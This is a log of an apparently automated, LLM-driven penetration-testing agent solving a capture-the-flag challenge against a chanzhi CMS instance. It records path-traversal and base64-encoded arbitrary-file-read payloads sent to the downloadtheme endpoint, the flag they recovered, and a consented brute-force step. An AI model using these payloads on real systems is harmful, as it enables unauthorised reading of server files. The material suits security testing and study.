+2026-12-07 09:01:22,936 [INFO] 01:01:22 [info     ] response_diff_done             artifacts=1 baseline=200/0 param=theme url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' variants=6 verdict=hit
+2026-12-07 09:01:22,936 [INFO] 01:01:22 [info     ] confirm_done                   param=theme precondition=- url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc' verdict=confirmed vuln_type=任意文件读取
+2026-12-07 09:01:22,939 [INFO] 01:01:22 [info     ] raw_output_saved               chars=2468 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\confirm_file_read_1796605282938_95c47a8a.json tool=confirm_file_read truncated=False
+2026-12-07 09:01:22,939 [INFO] 01:01:22 [info     ] Tool executed successfully     execution_time=1.506075382232666 tool=confirm_file_read
+2026-12-07 09:01:23,128 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:23,340 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=admin&f=index "HTTP/1.1 200 OK"
+2026-12-07 09:01:23,540 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme "HTTP/1.1 200 OK"
+2026-12-07 09:01:23,667 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=/flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:23,831 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=%252Fflag "HTTP/1.1 200 OK"
+2026-12-07 09:01:23,972 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc "HTTP/1.1 200 OK"
+2026-12-07 09:01:24,094 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc%3D "HTTP/1.1 200 OK"
+2026-12-07 09:01:24,260 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=../../../../flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:24,405 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=flag "HTTP/1.1 200 OK"
+2026-12-07 09:01:24,410 [INFO] 01:01:24 [info     ] response_diff_done             artifacts=1 baseline=200/0 param=theme url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme' variants=6 verdict=hit
+2026-12-07 09:01:24,410 [INFO] 01:01:24 [info     ] confirm_done                   param=theme precondition=- url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc' verdict=confirmed vuln_type=任意文件读取
+2026-12-07 09:01:24,413 [INFO] 01:01:24 [info     ] raw_output_saved               chars=2468 path=C:\Users\杨宇豪\Downloads\TsecAgent-yhtt\TsecAgent-yhtt\langGraph\deepagent\data\raw\20261207\confirm_file_read_1796605284412_95c47a8a.json tool=confirm_file_read truncated=False
+2026-12-07 09:01:24,413 [INFO] 01:01:24 [info     ] Tool executed successfully     execution_time=1.4733612537384033 tool=confirm_file_read
+2026-12-07 09:01:24,415 [INFO] 01:01:24 [info     ] redblue_adjudicated            fid=F-f21a78f7 reason=decoy_confirmed verdict=WEAK
+2026-12-07 09:01:25,693 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:27,738 [INFO] 01:01:27 [info     ] llm_usage                      cache_hit_tok=256 fast=True head='你是一名对抗式**证伪者**（Red-Team Refuter）。你的唯' in_tok=1939 model=deepseek-flash out_tok=316 prompt_chars=4088 reasoning_tok=0 resp_chars=621
+2026-12-07 09:01:29,098 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:30,520 [INFO] 01:01:30 [info     ] llm_usage                      cache_hit_tok=1792 fast=True head='你是一名对抗式**证伪者**（Red-Team Refuter）。你的唯' in_tok=1939 model=deepseek-flash out_tok=220 prompt_chars=4088 reasoning_tok=0 resp_chars=452
+2026-12-07 09:01:30,521 [INFO] 01:01:30 [info     ] refuter_early_stop             collected=2 paths=3
+2026-12-07 09:01:30,521 [INFO] 01:01:30 [info     ] refuter_majority_vote          collected=2 inconclusive=0 paths=3 refuted=2 survived=0 verdict=REFUTED
+2026-12-07 09:01:30,523 [WARNING] 01:01:30 [warning  ] llm_refute_overridden_by_artifact fid=F-f21a78f7 rebuttal="声称的'任意文件读取'证据实际是 base64 解码后读取固定文件，且关键证据片段在原始输出中无法逐字回读，因果链断裂。；所谓'任意文件读取'的因果链不成立：payload 是 base64 编码的 '/flag'，而服务端只是把 theme 参数当作主题名做 base64 解码后返回了内容，'/flag' 等真实路径变体全部返回空（len=0），说明并未发生"
+2026-12-07 09:01:30,524 [INFO] 01:01:30 [info     ] llm_refute_verdict             fid=F-f21a78f7 verdict=INCONCLUSIVE
+2026-12-07 09:01:30,524 [INFO] 01:01:30 [info     ] confirmed_vuln_from_engine     url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme&theme=L2ZsYWc' vuln_type=任意文件读取 weak=False
+2026-12-07 09:01:30,525 [INFO] 01:01:30 [info     ] finding_recorded               confidence=L4 fid=F-0ebcdb43 status=REFUTED verdict=REFUTED vuln_type=SQL注入
+2026-12-07 09:01:30,527 [INFO] 01:01:30 [info     ] chain_auto_advance             blocked_at= params=['theme', 'path'] product='chanzhi (蝉知企业门户)' tools=['confirm_file_read', 'confirm_file_read']
+2026-12-07 09:01:30,785 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html "HTTP/1.1 200 OK"
+2026-12-07 09:01:30,792 [WARNING] 01:01:30 [warning  ] confirm_blocked                kind=任意文件读取 reason=login_page status=200 url=http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html
+2026-12-07 09:01:30,793 [INFO] 01:01:30 [info     ] confirm_done                   param=theme precondition=login_page url=http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html verdict=inconclusive vuln_type=任意文件读取
+2026-12-07 09:01:30,795 [INFO] 01:01:30 [info     ] chain_auto_advance_exec        tool=confirm_file_read verdict=inconclusive
+2026-12-07 09:01:30,795 [INFO] 01:01:30 [info     ] finding_recorded               confidence=L3 fid=F-27e0cb73 status=CANDIDATE verdict=CANDIDATE vuln_type=任意文件读取
+2026-12-07 09:01:31,054 [INFO] HTTP Request: GET http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html "HTTP/1.1 200 OK"
+2026-12-07 09:01:31,062 [WARNING] 01:01:31 [warning  ] confirm_blocked                kind=任意文件读取 reason=login_page status=200 url=http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html
+2026-12-07 09:01:31,063 [INFO] 01:01:31 [info     ] confirm_done                   param=path precondition=login_page url=http://node4.anna.nssnode.cn:21417/index.php/download/chanzhi2.5.2-1.html verdict=inconclusive vuln_type=任意文件读取
+2026-12-07 09:01:31,064 [INFO] 01:01:31 [info     ] chain_auto_advance_exec        tool=confirm_file_read verdict=inconclusive
+2026-12-07 09:01:31,064 [INFO] 01:01:31 [info     ] finding_recorded               confidence=L3 fid=F-b65e308b status=CANDIDATE verdict=CANDIDATE vuln_type=任意文件读取
+2026-12-07 09:01:31,086 [INFO] 01:01:31 [info     ] reflector_start                result_count=18
+2026-12-07 09:01:32,387 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:40,633 [INFO] 01:01:40 [info     ] llm_usage                      cache_hit_tok=1024 fast=True head='你是一名严谨的渗透测试工程师，深度分析本轮测试结果，提取有价值的发现。 ' in_tok=6206 model=deepseek-flash out_tok=1733 prompt_chars=15377 reasoning_tok=0 resp_chars=4025
+2026-12-07 09:01:40,648 [INFO] 01:01:40 [info     ] goal_achieved_blocked_by_check covered=[]
+2026-12-07 09:01:40,649 [INFO] 01:01:40 [info     ] goal_artifact_found            round=1 token=NSSCTF{b614160e-1d32-4147-940b-cff2d6e29227} tool=confirm_file_read url='http://node4.anna.nssnode.cn:21417/admin.php?m=ui&f=downloadtheme'
+2026-12-07 09:01:41,894 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:43,715 [INFO] 01:01:43 [info     ] llm_usage                      cache_hit_tok=0 fast=True head='你是一名对抗式**证伪者**（Red-Team Refuter）。你的唯' in_tok=2661 model=deepseek-flash out_tok=311 prompt_chars=5250 reasoning_tok=0 resp_chars=591
+2026-12-07 09:01:44,961 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:46,830 [INFO] 01:01:46 [info     ] llm_usage                      cache_hit_tok=2432 fast=True head='你是一名对抗式**证伪者**（Red-Team Refuter）。你的唯' in_tok=2661 model=deepseek-flash out_tok=326 prompt_chars=5250 reasoning_tok=0 resp_chars=623
+2026-12-07 09:01:46,832 [INFO] 01:01:46 [info     ] refuter_early_stop             collected=2 paths=3
+2026-12-07 09:01:46,832 [INFO] 01:01:46 [info     ] refuter_majority_vote          collected=2 inconclusive=0 paths=3 refuted=0 survived=2 verdict=SURVIVED
+2026-12-07 09:01:46,836 [INFO] 01:01:46 [info     ] poc_not_reproduced_downgraded  reason='本轮结果中找不到含该 payload 的可复现代码' vuln_type=A05-安全配置错误
+2026-12-07 09:01:46,840 [INFO] 01:01:46 [info     ] route_stats                    dead=0 gain=36 grammars=14 zero_streak=0
+2026-12-07 09:01:46,841 [INFO] 01:01:46 [info     ] confirmed_vuln_added           proof='admin.php?m=ui&f=downloadtheme 的 theme 参数接受 base64 路径，传入 L2ZsYWc（/flag）直接返回 flag 原文' vuln_type=A05-安全配置错误
+2026-12-07 09:01:46,843 [INFO] 01:01:46 [info     ] knowledge_saved_fallback       category=general doc_id=3a27d836-f3a6-4dfc-addc-618e4899e715 title='已确认: A05-安全配置错误 - admin.php?m=ui&f=downloadtheme 的 theme 参数接受 base64 路径，传入 L2Z'
+2026-12-07 09:01:46,844 [INFO] 01:01:46 [info     ] vuln_saved_to_knowledge        doc_id=3a27d836-f3a6-4dfc-addc-618e4899e715 vuln_type=A05-安全配置错误
+2026-12-07 09:01:46,844 [INFO] 01:01:46 [info     ] direction_completed            focus=A05-安全配置错误
+2026-12-07 09:01:46,845 [INFO] 01:01:46 [info     ] round_streak                   chains=3 confirmed=2 needs_evidence=False no_finding_streak=0 open_scenarios=5 pending_cases=16 round=1 routes=64 suspected=0 tasks=15 unproductive_streak=0
+2026-12-07 09:01:48,010 [INFO] 01:01:48 [info     ] consent_answer_recorded        cap=900 klass=brute qid=Q1 session_id=flow1207085825 status=approved
+2026-12-07 09:01:48,015 [INFO] 01:01:48 [info     ] answer_injected                qid=Q1 session_id=flow1207085825
+2026-12-07 09:01:48,016 [INFO] 01:01:48 [info     ] consent_answer_deferred        qid=Q1 session_id=flow1207085825
+2026-12-07 09:01:48,136 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:01:49,662 [INFO] 01:01:49 [info     ] llm_usage                      cache_hit_tok=0 fast=True head='从以下成功的工具执行中提取可复用的 STE（Strategy-Tacti' in_tok=424 model=deepseek-flash out_tok=235 prompt_chars=975 reasoning_tok=0 resp_chars=546
+2026-12-07 09:01:49,667 [INFO] 01:01:49 [info     ] knowledge_saved_fallback       category=experience doc_id=7a36bb02-9967-4316-8dcf-7316b35c899a title=在获得有效凭据后，针对疑似文件读取的参数进行确定性探测，并利用路径编码绕过过滤，直接读取目标文件。
+2026-12-07 09:01:49,668 [INFO] 01:01:49 [info     ] goal_artifact_achieved_to_summarize round=2 token=NSSCTF{b614160e-1d32-4147-940b-cff2d6e29227} tool=confirm_file_read
+2026-12-07 09:01:49,708 [INFO] 01:01:49 [info     ] summarizer_start               chains=3 confirmed=2 round=2 routes=64 scenarios=5 stop_reason=goal_achieved
+2026-12-07 09:01:50,763 [INFO] 01:01:50 [info     ] answer_facts_extracted         cookies=0 cookies_injected=0 credentials=1 params=0 qid=Q2 session_id=flow1207085825 urls=0
+2026-12-07 09:01:50,764 [INFO] 01:01:50 [info     ] answer_injected                qid=Q2 session_id=flow1207085825
+2026-12-07 09:01:50,907 [INFO] HTTP Request: POST https://api.deepseek.com/v1/chat/completions "HTTP/1.1 200 OK"
+2026-12-07 09:02:06,676 [INFO] 01:02:06 [info     ] llm_stream_usage               chunks=3278 model=deepseek-flash prompt_chars=11411 resp_chars=6461
+2026-12-07 09:02:06,678 [INFO] 01:02:06 [info     ] summarizer_done                report_len=6907
+2026-12-07 09:02:06,688 [INFO] 01:02:06 [info     ] run_metrics                    endpoints=4 endpoints_used=4 fact_rate=0.5 never_used=['browser_execute_js', 'browser_get_content', 'browser_navigate', 'browser_screenshot', 'caido_replay', 'confirm_idor', 'confirm_upload', 'execute_python', 'execute_shell', 'filter_profile', 'flow_query', 'framework_probe'] params=4 params_tried=0 session_id=flow1207085825 silent=['confirm_sqli×2', 'cred_spray×2'] skill_expanded=0 skill_reads=0
+2026-12-07 09:02:06,703 [INFO] 01:02:06 [info     ] session_state_saved            chains=3 routes=64 session_id=flow1207085825
+2026-12-07 09:02:06,822 [INFO] 01:02:06 [info     ] task_done                      report_len=6907 session_id=flow1207085825
+INFO:     127.0.0.1:43451 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:02:09,456 [INFO] 01:02:09 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:02:10,012 [INFO] 01:02:10 [info     ] ws_disconnected                session_id=flow1207085825
+INFO:     127.0.0.1:48327 - "WebSocket /ws/flow1207085825" [accepted]
+INFO:     connection open
+2026-12-07 09:02:12,243 [INFO] 01:02:12 [info     ] ws_connected                   session_id=flow1207085825
+2026-12-07 09:02:12,857 [INFO] 01:02:12 [info     ] ws_disconnected                session_id=flow1207085825
+2026-12-07 09:02:13,521 [INFO] 01:02:13 [info     ] ws_disconnected                session_id=flow1207085825
